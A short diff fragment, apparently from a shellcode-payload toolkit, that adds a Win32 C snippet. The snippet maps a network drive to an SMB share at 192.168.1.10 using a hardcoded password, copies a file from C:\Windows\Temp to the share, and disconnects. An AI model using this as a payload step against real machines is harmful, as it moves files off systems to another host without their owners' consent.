@@ -52,6 +52,20 @@ int main(void)
 
     return 0;
 }
+
+Mapped-drive variant:
+If you want Z: instead of a direct UNC copy:
+nr.dwType      = RESOURCETYPE_DISK;
+nr.lpLocalName = (LPSTR)"Z:";
+nr.lpRemoteName = (LPSTR)"\\\\192.168.1.10\\share";
+
+WNetAddConnection2A(&nr, "P@ssw0rd!", "osed", CONNECT_TEMPORARY);
+
+CopyFileA("C:\\Windows\\Temp\\local.txt",
+          "Z:\\remote.txt",
+          FALSE);
+
+WNetCancelConnection2A("Z:", 0, TRUE);
 '''
 
 from shellcode.payload_utils import (
